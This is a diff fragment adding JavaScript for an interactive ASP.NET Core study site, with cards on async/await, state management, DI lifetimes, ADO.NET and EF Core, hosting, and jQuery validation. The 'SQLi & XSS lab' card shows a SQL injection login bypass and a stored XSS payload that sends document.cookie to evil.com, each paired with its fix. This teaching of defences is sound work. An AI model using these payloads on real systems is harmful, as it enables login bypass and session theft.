+            '<div class="tarrow">↑ implements</div>' +
+            '<div class="trow"><div class="tnode abs"><b>Shape</b><span>abstract · shared code, one base</span></div></div>' +
+            '<div class="tarrow">↓ inherits</div>' +
+            '<div class="trow"><div class="tnode"><b>Circle</b><span>normal leaf</span></div><div class="tnode seal"><b>Square</b><span>sealed · no subclass</span></div></div>' +
+          '</div>' +
+          '<div class="scrollx"><table class="vtbl"><tr><th></th><th>abstract class</th><th>interface</th><th>sealed class</th></tr>' +
+          '<tr><td>Fields / state</td><td>Yes</td><td>No (contract only)</td><td>Yes</td></tr>' +
+          '<tr><td>Shared code</td><td>Yes</td><td>Default members only</td><td>Yes, but no override</td></tr>' +
+          '<tr><td>Inheritance</td><td>One base class</td><td>Many implemented</td><td>None allowed (CS0509)</td></tr>' +
+          '<tr><td>Use when</td><td>common base + logic</td><td>a contract for many types</td><td>leaf / stop extension</td></tr></table></div></div>';
+
+      function draw() {
+        var c = CARDS[cur];
+        body.querySelector("#oopCard").innerHTML =
+          '<div class="vkey"><b>' + esc(c.name) + '</b><span>' + esc(c.rule) + '</span></div>' +
+          '<pre class="code">' + esc(c.code) + '</pre>' +
+          '<p class="vnote"><b>Use it when:</b> ' + esc(c.use) + '</p>' +
+          (cur === "sealed" ? '<div class="vctl" style="margin:12px 0 0"><button class="ghost" id="trySeal">Try: class BigSquare : Square { }</button></div><div class="vmsg bad" id="sealMsg" hidden></div>' : "");
+        if (cur === "sealed") {
+          body.querySelector("#trySeal").addEventListener("click", function () {
+            var m = body.querySelector("#sealMsg"); m.hidden = false;
+            m.textContent = "error CS0509: 'BigSquare': cannot derive from sealed type 'Square'";
+          });
+        }
+        Array.prototype.forEach.call(body.querySelectorAll("[data-o]"), function (b) { b.setAttribute("aria-pressed", String(b.dataset.o === cur)); });
+      }
+      body.querySelector("#oopTabs").addEventListener("click", function (e) {
+        var b = e.target.closest("[data-o]"); if (!b) return; cur = b.dataset.o; draw();
+      });
+      draw();
+    }
+  },
+
+  { id: "async", nav: "async / await", u: "U1",
+    tag: "U1 · Language Preliminaries", title: "async/await: the thread is freed while I/O runs",
+    logic: "<b>async</b> marks a method that can pause; <b>await</b> returns the thread to the pool until the awaited operation completes, then a continuation resumes after it. No thread sits blocked on a disk read, so the server serves more users.",
+    marks: [
+      { m: "Definition · 1", t: "<code>async</code> marks a method that may suspend; <code>await</code> pauses it until the awaited <code>Task</code> completes — without blocking the thread." },
+      { m: "Why web · 1", t: "The request thread returns to the pool while I/O is in flight, so the server handles more concurrent requests." },
+      { m: "Code · 2", t: "<code>using var sr = new StreamReader(\"data.txt\"); return await sr.ReadToEndAsync();</code>" },
+      { m: "How it works · 1", t: "The compiler builds a state machine; the continuation runs when the I/O completes; exceptions surface at the <code>await</code>." }
+    ],
+    build: function (body) {
+      var STEPS = [
+        { title: "Call the async method", thread: "T1 · running ReadAsync()", io: "idle", d: "ReadAsync() calls sr.ReadToEndAsync(). The runtime starts the read and returns an incomplete Task." },
+        { title: "await suspends the method", thread: "T1 · returned to pool", io: "read in flight", d: "await sees the Task is not complete: the method returns a Task to its caller and T1 goes back to the pool — it is not blocked." },
+        { title: "The thread serves other work", thread: "T1 · serving request B", io: "read in flight", d: "A synchronously blocked thread would sit idle; here T1 picks up another request. That is why async scales I/O-bound work." },
+        { title: "I/O completes", thread: "T2 · continuation queued", io: "read complete", d: "The OS signals completion; the state machine's continuation is scheduled on a pool thread (T2)." },
+        { title: "Continuation resumes", thread: "T2 · resumes after await", io: "idle", d: "The rest of the method runs with the string result; the compiler's state machine restores the locals." },
+        { title: "Task completes", thread: "T2 · result returned", io: "idle", d: "Callers awaiting the method get the result — or the exception, through normal try/catch." }
+      ];
+      body.innerHTML =
+        '<div class="vcard"><div class="vctl">' +
+          '<button class="ghost" id="aprev">← Prev</button><button class="go" id="anext">Next →</button><button class="ghost" id="aauto">Auto ▶</button>' +
+          '<span class="vstep" id="astep"></span></div>' +
+          '<div class="lanes">' +
+            '<div class="lane"><div class="lanename">Thread lane</div><div class="laneval" id="athread"></div></div>' +
+            '<div class="lane"><div class="lanename">I/O lane</div><div class="laneval" id="aio"></div></div>' +
+          '</div><div class="vkey" id="akey"></div></div>' +
+        '<div class="vcard"><h3 class="vh3">The shape to write (bank answer)</h3>' +
+          '<pre class="code">' + esc('using System.IO;\nasync Task<string> ReadAsync() {\n  using var sr = new StreamReader("data.txt");\n  return await sr.ReadToEndAsync();\n}\n// string text = await ReadAsync();') + '</pre>' +
+          '<p class="vnote"><b>Why it matters:</b> freeing the thread on I/O lets one server handle more users. <b>Avoid:</b> <code>.Result</code> (blocks), <code>async void</code>, awaiting one by one — use <code>Task.WhenAll</code> for parallel work.</p></div>';
+      var i = 0, auto = null;
+      function draw() {
+        body.querySelector("#athread").textContent = STEPS[i].thread;
+        body.querySelector("#aio").textContent = STEPS[i].io;
+        body.querySelector("#akey").innerHTML = '<b>' + esc(STEPS[i].title) + '</b><span>' + esc(STEPS[i].d) + '</span>';
+        body.querySelector("#astep").textContent = "Step " + (i + 1) + " of " + STEPS.length;
+      }
+      function go(n) { i = Math.max(0, Math.min(STEPS.length - 1, n)); draw(); }
+      function stopAuto() { if (auto) { clearInterval(auto); auto = null; body.querySelector("#aauto").textContent = "Auto ▶"; } }
+      body.querySelector("#aprev").addEventListener("click", function () { go(i - 1); });
+      body.querySelector("#anext").addEventListener("click", function () { go(i + 1); });
+      body.querySelector("#aauto").addEventListener("click", function () {
+        if (auto) { stopAuto(); return; }
+        if (i === STEPS.length - 1) i = 0;
+        draw(); body.querySelector("#aauto").textContent = "Pause ❚❚";
+        auto = setInterval(function () {
+          if (i >= STEPS.length - 1) { stopAuto(); return; }
+          i++; draw();
+        }, 1300);
+        timers.push(auto);
+      });
+      draw();
+    }
+  },
+
+  { id: "state", nav: "State management", u: "U6",
+    tag: "U6 · State Management", title: "What survives what — pick the store by lifetime",
+    logic: "HTTP forgets every request, so state must live somewhere. <b>ViewData/ViewBag</b> = one request · <b>TempData</b> = one redirect (read once) · <b>Session</b> = whole user session · <b>Cookie/localStorage/query string</b> = client side · <b>Cache</b> = server, shared by all users.",
+    marks: [
+      { m: "Definition · 1", t: "State management = techniques that preserve user/session data across stateless HTTP requests, client-side or server-side." },
+      { m: "ViewData/ViewBag · 1", t: "Server memory, current request only; passed from controller to view; gone after the response." },
+      { m: "TempData · 1", t: "Survives one redirect and is removed when read — use it for Post-Redirect-Get messages." },
+      { m: "Session · 1", t: "Per-user server store keyed by a session cookie; lives for the whole session until timeout." },
+      { m: "Client-side · 1", t: "Cookie (~4 KB, sent every request), query string (visible, bookmarks), localStorage (JS only, 5–10 MB)." }
+    ],
+    build: function (body) {
+      var COLS = ["Request 1", "Redirect 302", "Next request", "Later"];
+      var ROWS = [
+        { name: "ViewData / ViewBag", cells: ["set", "off", "off", "off"],
+          where: "Server memory, controller → view", life: "One request. Gone as soon as the response is sent.",
+          use: "Passing a title, list or message from an action to its Razor view." },
+        { name: "TempData", cells: ["set", "on", "off", "off"],
+          where: "Cookie or session, read-once", life: "Survives one redirect; removed after it is read.",
+          use: "Post-Redirect-Get: 'Record saved' message shown after the redirect." },
+        { name: "Session", cells: ["on", "on", "on", "on"],
+          where: "Server memory + session-id cookie", life: "Whole user session until timeout or abandon.",
+          use: "Per-user data such as login context, cart; needs AddSession + UseSession." },
+        { name: "Cookie", cells: ["on", "on", "on", "on"],
+          where: "Browser, ~4 KB per cookie", life: "Until expiry; sent with every request to that domain.",
+          use: "Auth ticket, theme, language. Set HttpOnly, Secure and SameSite for identity." },
+        { name: "Query string", cells: ["set", "maybe", "maybe", "maybe"],
+          where: "The URL itself (?page=2)", life: "As long as the URL is kept or shared.",
+          use: "Filters, paging, bookmarkable links — never secrets." },
+        { name: "Cache (server)", cells: ["on", "on", "on", "on"],
+          where: "Server memory or distributed cache", life: "Until expiry or explicit invalidation.",
+          use: "Expensive data shared by all users (e.g. product list); invalidate on change." },
+        { name: "localStorage", cells: ["on", "on", "on", "on"],
+          where: "Browser, JavaScript only, 5–10 MB", life: "Until cleared; never sent automatically.",
+          use: "UI preferences. Readable by injected script, so never store tokens there." }
+      ];
+      var cur = 1;
+      body.innerHTML = '<div class="vcard"><div class="scrollx"><div class="stategrid" id="sgrid"></div></div>' +
+        '<p class="vnote">Click a row to see where it lives and when it dies.</p></div>' +
+        '<div class="vcard" id="sdetail"></div>';
+      function draw() {
+        var html = '<div class="sgcell sghead"></div>' + COLS.map(function (c) { return '<div class="sgcell sghead">' + c + '</div>'; }).join("");
+        ROWS.forEach(function (r, idx) {
+          html += '<div class="sgcell sgname ' + (idx === cur ? "sel" : "") + '" data-r="' + idx + '">' + esc(r.name) + '</div>';
+          r.cells.forEach(function (c) {
+            html += '<div class="sgcell sgc-' + c + '">' + ({ on: "kept", set: "set here", off: "gone", maybe: "only if kept in URL" }[c] || "") + '</div>';
+          });
+        });
+        body.querySelector("#sgrid").innerHTML = html;
+        var r = ROWS[cur];
+        body.querySelector("#sdetail").innerHTML =
+          '<div class="vkey"><b>' + esc(r.name) + '</b><span>' + esc(r.life) + '</span></div>' +
+          '<p class="vnote"><b>Where:</b> ' + esc(r.where) + '</p>' +
+          '<p class="vnote"><b>Use for:</b> ' + esc(r.use) + '</p>';
+      }
+      body.querySelector("#sgrid").addEventListener("click", function (e) {
+        var n = e.target.closest("[data-r]"); if (!n) return; cur = Number(n.dataset.r); draw();
+      });
+      draw();
+    }
+  },
+
+  { id: "di", nav: "DI lifetimes", u: "U4",
+    tag: "U4 · ASP.NET Core MVC", title: "Dependency injection: Singleton vs Scoped vs Transient",
+    logic: "Don't <code>new</code> your dependencies: declare them in the constructor and the <b>IoC container</b> builds them. The lifetime decides whether the instance is shared by the whole app, shared per HTTP request, or created fresh on every resolution.",
+    marks: [
+      { m: "DI · 1", t: "A class does not create its dependencies; it declares them (usually in the constructor) and an outside party supplies them." },
+      { m: "IoC container · 1", t: "Registers type mappings, resolves constructor parameters recursively, manages lifetimes and disposes objects." },
+      { m: "Lifetimes · 2", t: "<b>Singleton</b> — one per application · <b>Scoped</b> — one per HTTP request · <b>Transient</b> — new on every resolve." },
+      { m: "Example · 1", t: "<code>builder.Services.AddScoped<IStudentService, StudentService>();</code> and a constructor <code>public StudentController(IStudentService svc)</code>." },
+      { m: "Benefit · 1", t: "Loose coupling, easy mocking in tests, one place to swap an implementation." }
+    ],
+    build: function (body) {
+      var reqs = [], n = 0;
+      body.innerHTML =
+        '<div class="vctl"><button class="go" id="dnew">+ New request</button><button class="ghost" id="dreset">Reset</button><span class="vstep" id="dstep"></span></div>' +
+        '<div class="vcard"><div class="scrollx"><table class="vtbl di" id="dtbl"></table></div>' +
+          '<p class="vnote">Each column is one HTTP request. Transient is resolved twice per request (two services asking for it) — both are new.</p></div>' +
+        '<div class="vcard"><pre class="code">' + esc('builder.Services.AddSingleton<IClock, SystemClock>();\nbuilder.Services.AddScoped<IOrderService, OrderService>();\nbuilder.Services.AddTransient<IEmailSender, SmtpEmailSender>();') + '</pre>' +
+          '<p class="vnote"><b>Constructor injection:</b> the controller declares what it needs; the container resolves it and also disposes it.</p></div>';
+      function draw() {
+        var head = '<tr><th>Service</th>' + reqs.map(function (r) { return '<th>Request ' + r.n + '</th>'; }).join("") + '</tr>';
+        var single = '<tr><td><b>Singleton</b></td>' + reqs.map(function () { return '<td><span class="inst s">S1</span><small>same instance</small></td>'; }).join("") + '</tr>';
+        var scoped = '<tr><td><b>Scoped</b></td>' + reqs.map(function (r) { return '<td><span class="inst c">' + r.scoped + '</span><small>one per request</small></td>'; }).join("") + '</tr>';
+        var trans = '<tr><td><b>Transient</b></td>' + reqs.map(function (r) {
+          return '<td><span class="inst t">' + r.trans[0] + '</span><span class="inst t">' + r.trans[1] + '</span><small>new every resolve</small></td>';
+        }).join("") + '</tr>';
+        body.querySelector("#dtbl").innerHTML = head + single + scoped + trans;
+        body.querySelector("#dstep").textContent = reqs.length + " of 4 requests";
+        body.querySelector("#dnew").disabled = reqs.length >= 4;
+      }
+      function add() { if (reqs.length >= 4) return; n++; reqs.push({ n: n, scoped: "C" + n, trans: ["T" + (2 * n - 1), "T" + (2 * n)] }); draw(); }
+      body.querySelector("#dnew").addEventListener("click", add);
+      body.querySelector("#dreset").addEventListener("click", function () { reqs = []; n = 0; add(); });
+      add();
+    }
+  },
+
+  { id: "db", nav: "ADO.NET & ORM", u: "U5",
+    tag: "U5 · Working with Database", title: "ADO.NET is the manual path; an ORM maps classes to tables",
+    logic: "ADO.NET: <b>Connection → Command → ExecuteReader → map rows → close</b>. An ORM (Entity Framework) does the same mapping for you: <b>C# class ↔ table, object ↔ row</b>, and you query with LINQ instead of SQL strings.",
+    marks: [
+      { m: "ADO.NET flow · 2", t: "Open <code>SqlConnection</code> → create <code>SqlCommand</code> with SQL + parameters → <code>ExecuteReader()</code> → loop <code>while (r.Read())</code> → map columns to objects → dispose/close." },
+      { m: "Parameters · 1", t: "Use <code>@p</code> and <code>Parameters.AddWithValue</code> — values are sent separately, so they can never become SQL." },
+      { m: "ORM · 1", t: "Object-Relational Mapper: maps classes to tables and objects to rows; less boilerplate, type-safe LINQ, relationships, migrations." },
+      { m: "EF flow · 1", t: "<code>DbContext</code> + <code>DbSet&lt;T&gt;</code> → LINQ query → EF translates to parameterised SQL → tracked entities → <code>SaveChangesAsync()</code>." }
+    ],
+    build: function (body) {
+      var MODES = {
+        ado: { label: "ADO.NET · connected", steps: [
+          { t: "Open the connection", d: "Create SqlConnection with the connection string and open it.", code: 'using var con = new SqlConnection(cs);\ncon.Open();' },
+          { t: "Command + parameter", d: "SQL text and the value travel separately; the parameter is added to the command, not concatenated.", code: 'var cmd = new SqlCommand("SELECT ID, Name, Price FROM BOOK WHERE Price > @p", con);\ncmd.Parameters.AddWithValue("@p", 1000);' },
+          { t: "ExecuteReader()", d: "Runs the query and returns a forward-only, read-only stream of rows; the connection stays open.", code: "using var r = cmd.ExecuteReader();" },
+          { t: "Loop the rows", d: "Read each row and map its columns into a C# object.", code: 'while (r.Read())\n  list.Add(new Book { ID = (int)r["ID"], Name = r["Name"].ToString(), Price = (decimal)r["Price"] });' },
+          { t: "Dispose", d: "The using blocks close the reader and connection and return the connection to the pool.", code: "// end of using scope → Dispose()" }
+        ]},
+        ef: { label: "EF Core · ORM", steps: [
+          { t: "Model + DbContext", d: "A plain class Book maps to table BOOK; the DbContext holds DbSet<T> — the session with the database.", code: 'public class AppDbContext : DbContext {\n  public DbSet<Book> Books => Set<Book>();\n}' },
+          { t: "LINQ query", d: "Write a strongly typed C# query; no SQL string.", code: "var books = await _db.Books.Where(b => b.Price > 1000).ToListAsync();" },
+          { t: "Translate + parameterise", d: "EF builds parameterised SQL for the provider — injection-safe by construction.", code: "SELECT [b].[ID], [b].[Name], [b].[Price] FROM [BOOK] AS [b] WHERE [b].[Price] > @__p_0" },
+          { t: "Materialise + track", d: "Rows become Book entities; the change tracker records any later edits.", code: "// EF tracks each returned Book" },
+          { t: "SaveChangesAsync", d: "Inserts, updates and deletes are written together in one transaction.", code: 'db.Books.Add(new Book { Name = "C#", Price = 900 });\nawait db.SaveChangesAsync();' }
+        ]}
+      };
+      var cur = "ado", i = 0;
+      body.innerHTML =
+        '<div class="vctl" id="dbTabs">' + Object.keys(MODES).map(function (k) {
+          return '<button class="ghost" data-d="' + k + '">' + esc(MODES[k].label) + '</button>';
+        }).join("") + '</div>' +
+        '<div class="vcard"><div class="vctl"><button class="ghost" id="dbprev">← Prev</button><button class="ghost" id="dbnext">Next →</button><span class="vstep" id="dbstep"></span></div>' +
+        '<div class="pipe" id="dbpipe"></div><div class="vkey" id="dbkey"></div><pre class="code" id="dbcode"></pre></div>';
+      function draw() {
+        var m = MODES[cur];
+        body.querySelector("#dbpipe").innerHTML = m.steps.map(function (s, k) {
+          var cl = k < i ? "pass" : k === i ? "now" : "";
+          return '<div class="stage ' + cl + '"><span class="no">' + (k + 1) + '</span><span class="name">' + esc(s.t) + '</span><span class="desc">' + esc(s.d) + '</span></div>';
+        }).join("");
+        body.querySelector("#dbkey").innerHTML = '<b>' + esc(m.steps[i].t) + '</b><span>' + esc(m.steps[i].d) + '</span>';
+        body.querySelector("#dbcode").textContent = m.steps[i].code;
+        body.querySelector("#dbstep").textContent = cur === "ado" ? "ADO.NET flow" : "EF Core flow";
+        Array.prototype.forEach.call(body.querySelectorAll("[data-d]"), function (b) { b.setAttribute("aria-pressed", String(b.dataset.d === cur)); });
+      }
+      function go(n) { i = Math.max(0, Math.min(MODES[cur].steps.length - 1, n)); draw(); }
+      body.querySelector("#dbTabs").addEventListener("click", function (e) {
+        var b = e.target.closest("[data-d]"); if (!b) return; cur = b.dataset.d; i = 0; draw();
+      });
+      body.querySelector("#dbprev").addEventListener("click", function () { go(i - 1); });
+      body.querySelector("#dbnext").addEventListener("click", function () { go(i + 1); });
+      draw();
+    }
+  },
+
+  { id: "sec", nav: "SQLi & XSS lab", u: "U8",
+    tag: "U8 · Securing ASP.NET Core", title: "Attack and defence lab: SQL injection and XSS",
+    logic: "Never let input become code. For SQL, <b>parameters</b> keep the value out of the SQL text. For HTML, <b>output encoding</b> turns the tag into text instead of markup.",
+    marks: [
+      { m: "SQLi cause + attack · 2", t: "Input is concatenated into SQL, so a quote ends the string: <code>' OR '1'='1' --</code> makes the WHERE always true and logs in as the first user." },
+      { m: "SQLi fix · 1", t: "Parameterised queries (<code>@n</code>, <code>@p</code>) or an ORM; validate input; least-privilege database user." },
+      { m: "XSS cause + attack · 2", t: "A comment stores <code>&lt;script&gt;fetch('http://evil.com?c='+document.cookie)&lt;/script&gt;</code>; if rendered raw, it runs in every visitor's browser and steals the cookie." },
+      { m: "XSS fix · 1", t: "Razor encodes <code>@</code> output by default; never <code>Html.Raw</code> on user data; add HttpOnly cookies and Content-Security-Policy." }
+    ],
+    build: function (body) {
+      body.innerHTML =
+        '<div class="vcard"><h3 class="vh3">SQL injection — the login form</h3>' +
+          '<div class="row2">' +
+            '<div class="field"><label>Name typed by the attacker</label><input id="sqlin" type="text" spellcheck="false" value="\' OR \'1\'=\'1\' --" /></div>' +
+            '<div class="field"><label>How the query is built</label><div class="seg" id="sqlmode">' +
+              '<button data-m="concat" aria-pressed="true">concatenated</button><button data-m="param" aria-pressed="false">parameterised</button></div></div>' +
+          '</div>' +
+          '<pre class="code" id="sqlout"></pre><div class="vmsg" id="sqlmsg"></div></div>' +
+        '<div class="vcard"><h3 class="vh3">XSS — a comment box</h3>' +
+          '<div class="row2">' +
+            '<div class="field"><label>Comment stored by the attacker</label><input id="xssin" type="text" spellcheck="false" value="&lt;script&gt;fetch(\'http://evil.com?c=\'+document.cookie)&lt;/script&gt;" /></div>' +
+            '<div class="field"><label>How the view renders it</label><div class="seg" id="xssmode">' +
+              '<button data-x="enc" aria-pressed="true">@comment (encoded)</button><button data-x="raw" aria-pressed="false">Html.Raw(comment)</button></div></div>' +
+          '</div>' +
+          '<div class="checks">' +
+            '<label><input type="checkbox" id="ckhttp" checked /> Cookie <code>HttpOnly</code></label>' +
+            '<label><input type="checkbox" id="cksec" checked /> Cookie <code>Secure</code></label>' +
+            '<label><input type="checkbox" id="cksame" checked /> Cookie <code>SameSite</code></label>' +
+          '</div>' +
+          '<p class="vnote" id="xsscap" style="margin-top:8px">What the browser receives (shown as text here — in a real page the raw case would execute):</p>' +
+          '<pre class="code" id="xssout"></pre><div class="vmsg" id="xssmsg"></div></div>';
+
+      var sqlMode = "concat", xssMode = "enc";
+      var qs = body.querySelector("#sqlin"), qo = body.querySelector("#sqlout"), qm = body.querySelector("#sqlmsg");
+      var xs = body.querySelector("#xssin"), xo = body.querySelector("#xssout"), xm = body.querySelector("#xssmsg");
+      var http = body.querySelector("#ckhttp"), sec = body.querySelector("#cksec"), same = body.querySelector("#cksame");
+
+      function drawSql() {
+        var v = qs.value;
+        Array.prototype.forEach.call(body.querySelectorAll("#sqlmode button"), function (b) { b.setAttribute("aria-pressed", String(b.dataset.m === sqlMode)); });
+        if (sqlMode === "concat") {
+          qo.textContent = "SELECT * FROM Users WHERE Name='" + v + "' AND Password='x'";
+          qm.className = "vmsg bad";
+          if (/or\s+'?1'?\s*=\s*'?1/i.test(v) || /--/.test(v)) {
+            qm.innerHTML = "<b>Vulnerable — login bypass.</b> The quote closes the Name string, <code>OR '1'='1'</code> makes the WHERE always true and <code>--</code> comments out the password check. The query returns every user, so the app signs in as the first one.";
+          } else {
+            qm.innerHTML = "<b>Vulnerable.</b> The value is pasted into the SQL text. Any quote in it can end the string and change the query — try <code>' OR '1'='1' --</code>.";
+          }
+        } else {
+          qo.textContent = "SELECT * FROM Users WHERE Name=@n AND Password=@p\n-- @n = " + JSON.stringify(v) + "   (sent separately as data)\n-- @p = \"x\"";
+          qm.className = "vmsg ok";
+          qm.innerHTML = "<b>Safe.</b> The value can never become SQL: the database reads <code>@n</code> as one literal value, so <code>' OR '1'='1' --</code> simply matches no user name.";
+        }
+      }
+      function drawXss() {
+        var v = xs.value;
+        Array.prototype.forEach.call(body.querySelectorAll("#xssmode button"), function (b) { b.setAttribute("aria-pressed", String(b.dataset.x === xssMode)); });
+        if (xssMode === "enc") {
+          xo.textContent = esc(v);
+          xm.className = "vmsg ok";
+          xm.innerHTML = "<b>Safe.</b> Razor encodes <code>@</code> output by default: the browser displays <code>&lt;script&gt;</code> as text and never runs it. In an attribute, JavaScript or URL context use the matching encoder (Razor does this per context).";
+        } else {
+          xo.textContent = v;
+          if (http.checked) {
+            xm.className = "vmsg warn";
+            xm.innerHTML = "<b>Script runs, cookie protected.</b> <code>Html.Raw</code> writes the input unencoded, so the browser executes it — still XSS. But <code>HttpOnly</code> hides the cookie from <code>document.cookie</code>, so the session cookie is not stolen. Fix the output, do not rely on the flag.";
+          } else {
+            xm.className = "vmsg bad";
+            xm.innerHTML = "<b>Script runs → cookie stolen.</b> <code>Html.Raw</code> writes the input unencoded; the script runs in every visitor's page and <code>document.cookie</code> returns the session cookie, which is sent to evil.com. With HttpOnly on, JavaScript could not read it.";
+          }
+        }
+      }
+      body.querySelector("#sqlmode").addEventListener("click", function (e) { var b = e.target.closest("[data-m]"); if (!b) return; sqlMode = b.dataset.m; drawSql(); });
+      body.querySelector("#xssmode").addEventListener("click", function (e) { var b = e.target.closest("[data-x]"); if (!b) return; xssMode = b.dataset.x; drawXss(); });
+      qs.addEventListener("input", drawSql);
+      xs.addEventListener("input", drawXss);
+      [http, sec, same].forEach(function (c) { c.addEventListener("change", drawXss); });
+      drawSql(); drawXss();
+    }
+  },
+
+  { id: "host", nav: "Hosting & deploy", u: "U9",
+    tag: "U9 · Hosting and Deployment", title: "From dotnet publish to a running host",
+    logic: "Publish once (<code>dotnet publish -c Release</code>), then put <b>Kestrel</b> behind a front end: IIS (in-process inside w3wp, or out-of-process proxied by ANCM), Nginx on Linux, or a Docker image. A <b>VM</b> virtualises hardware with its own guest OS; a <b>container</b> shares the host kernel and packages only the app and libraries.",
+    marks: [
+      { m: "Publish · 1", t: "<code>dotnet publish -c Release -o publish</code> compiles and copies the app, dependencies and runtime config." },
+      { m: "Host model · 2", t: "Kestrel is the built-in cross-platform server. IIS + <b>ANCM</b> in-process (inside w3wp) or out-of-process (proxy to Kestrel); Nginx reverse proxy on Linux; Docker image + container runtime." },
+      { m: "Configure · 1", t: "Production environment, secrets outside files, HTTPS + HSTS, Kestrel port; apply EF migrations." },
+      { m: "Verify · 1", t: "Start the app, hit the health endpoint, check logs; keep the app behind the proxy." }
+    ],
+    build: function (body) {
+      var STEPS = [
+        ["Publish", "dotnet publish -c Release -o publish — compiles and copies the app + dependencies."],
+        ["Choose host", "Kestrel direct, IIS + ANCM, Nginx reverse proxy, or Docker."],
+        ["Configure", "ASPNETCORE_ENVIRONMENT=Production; secrets out of files; HTTPS + HSTS; Kestrel port."],
+        ["Migrate", "dotnet ef database update (or apply migrations at startup)."],
+        ["Verify", "Start, hit /health, read logs; confirm the app is behind the proxy."]
+      ];
+      var HOSTS = {
+        inp: { label: "IIS · in-process", hot: 1, flow: [
+          ["Browser", "HTTPS request"],
+          ["IIS · w3wp.exe", "ANCM native module loads CoreCLR and the app inside the worker process"],
+          ["Your ASP.NET Core app", "runs on Kestrel's pipeline inside w3wp — no proxy hop, fastest on Windows"],
+          ["Response", "200 / 302 / 401 sent back"]
+        ], note: "Default on Windows when hosted in IIS. The Hosting Bundle installs the .NET runtime and ANCM." },
+        outp: { label: "IIS · out-of-process", hot: 2, flow: [
+          ["Browser", "HTTPS request"],
+          ["IIS w3wp + ANCM", "receives the request, manages the dotnet process"],
+          ["Kestrel · 127.0.0.1:5000", "reverse-proxied HTTP request to the app"],
+          ["Response", "proxied back through IIS"]
+        ], note: "IIS is the front end and reverse proxy; ANCM starts and watches the dotnet process." },
+        nginx: { label: "Nginx → Kestrel", hot: 2, flow: [
+          ["Browser", "HTTPS request"],
+          ["Nginx", "TLS termination, static files, load balancing"],
+          ["Kestrel · 127.0.0.1:5000", "the app (systemd service)"],
+          ["Response", "proxied back through Nginx"]
+        ], note: "The standard Linux setup: Nginx faces the internet, Kestrel binds loopback." },
+        docker: { label: "Docker container", hot: 3, flow: [
+          ["Browser", "HTTPS request"],
+          ["Container", "image: app + .NET runtime + libraries, built once"],
+          ["Container runtime", "runs the container on any host / Kubernetes"],
+          ["Response", "from any replica behind a load balancer"]
+        ], note: "Same image runs on dev, CI and production. The container shares the host OS kernel." }
+      };
+      var cur = "inp";
+      body.innerHTML =
+        '<div class="vcard"><h3 class="vh3">The deploy sequence (write these five lines)</h3><div class="pipe" id="hsteps"></div></div>' +
+        '<div class="vcard"><h3 class="vh3">Hosting models</h3><div class="vctl" id="htabs">' +
+          Object.keys(HOSTS).map(function (k) { return '<button class="ghost" data-h="' + k + '">' + esc(HOSTS[k].label) + '</button>'; }).join("") +
+        '</div><div class="hflow" id="hflow"></div><div class="vmsg" id="hnote"></div></div>' +
+        '<div class="vcard"><h3 class="vh3">VM vs container — the whole difference in two stacks</h3><div class="layers">' +
+          '<div class="lstack"><h4>Virtual machine</h4>' +
+            '<div class="layer acc">App A · App B<em>each has its own copy</em></div>' +
+            '<div class="layer">Bins / Libs<em>duplicated per VM</em></div>' +
+            '<div class="layer">Guest OS<em>full operating system per VM — GBs, minutes to boot</em></div>' +
+            '<div class="layer">Hypervisor<em>virtualises the hardware</em></div>' +
+            '<div class="layer">Host OS + hardware</div></div>' +
+          '<div class="lstack"><h4>Container</h4>' +
+            '<div class="layer acc">App A · App B<em>packaged with their libraries</em></div>' +
+            '<div class="layer">Bins / Libs<em>inside the image</em></div>' +
+            '<div class="layer">Container engine (Docker)<em>isolates processes, shares the kernel — MBs, seconds</em></div>' +
+            '<div class="layer">Host OS + hardware<em>one kernel, shared by all containers</em></div></div>' +
+        '</div><p class="vnote"><b>Isolation:</b> a VM has its own kernel, so isolation is stronger; containers are lighter and denser but share the host kernel.</p></div>';
+
+      body.querySelector("#hsteps").innerHTML = STEPS.map(function (s, i) {
+        return '<div class="stage"><span class="no">' + (i + 1) + '</span><span class="name">' + esc(s[0]) + '</span><span class="desc">' + esc(s[1]) + '</span></div>';
+      }).join("");
+
+      function draw() {
+        var h = HOSTS[cur];
+        body.querySelector("#hflow").innerHTML = h.flow.map(function (n, i) {
+          return (i ? '<span class="harrow">→</span>' : '') +
+            '<div class="hnode ' + (i === h.hot ? "hot" : "") + '"><b>' + esc(n[0]) + '</b><span>' + esc(n[1]) + '</span></div>';
+        }).join("");
+        body.querySelector("#hnote").innerHTML = '<b>' + esc(h.label) + '</b> — ' + esc(h.note);
+        Array.prototype.forEach.call(body.querySelectorAll("[data-h]"), function (b) { b.setAttribute("aria-pressed", String(b.dataset.h === cur)); });
+      }
+      body.querySelector("#htabs").addEventListener("click", function (e) {
+        var b = e.target.closest("[data-h]"); if (!b) return; cur = b.dataset.h; draw();
+      });
+      draw();
+    }
+  },
+
+  { id: "validate", nav: "jQuery validation", u: "U7",
+    tag: "U7 · Client-side Development", title: "jQuery form validation — stop the POST, then re-check on the server",
+    logic: "The handler binds to <b>submit</b>, tests each field with <code>$.trim</code>, and calls <code>e.preventDefault()</code> only when something is wrong. Valid data still goes to the server, which repeats the rules with data annotations — client validation is UX, not security.",
+    marks: [
+      { m: "Bind · 1", t: "<code>$(\"#f\").on(\"submit\", function (e) { ... })</code> — the handler runs before the form posts." },
+      { m: "Check fields · 1", t: "Trim each value; username/password must be non-empty; phone must match <code>/^[0-9]{10}$/</code>." },
+      { m: "Block · 2", t: "Set a flag; if invalid, <code>e.preventDefault()</code> and show the error message (and an error class)." },
+      { m: "Server re-check · 1", t: "Repeat the same rules on the server: data annotations + <code>ModelState.IsValid</code> — the client can be bypassed." }
+    ],
+    build: function (body) {
+      body.innerHTML =
+        '<div class="vcard"><div class="row2">' +
+          '<div class="field"><label>Username</label><input id="vu" type="text" /></div>' +
+          '<div class="field"><label>Password</label><input id="vp" type="password" /></div>' +
+          '<div class="field"><label>Phone (exactly 10 digits)</label><input id="vph" type="text" inputmode="numeric" /></div>' +
+          '<div class="field"><button class="go" id="vgo" style="width:100%;justify-content:center">Submit</button></div>' +
+        '</div><div class="log" id="vlog" style="margin-top:12px">Type values and press Submit — the same checks run as the bank answer.</div></div>' +
+        '<div class="vcard"><h3 class="vh3">Where the submit goes</h3><div class="flow2" id="vflow">' +
+          '<div class="fstep" data-f="0"><b>1 · submit event</b><span>$("#f").on("submit", handler) intercepts it</span></div>' +
+          '<div class="fstep" data-f="1"><b>2 · check fields</b><span>$.trim(value) !== "" for username and password</span></div>' +
+          '<div class="fstep" data-f="2"><b>3 · phone rule</b><span>/^[0-9]{10}$/ — exactly ten digits</span></div>' +
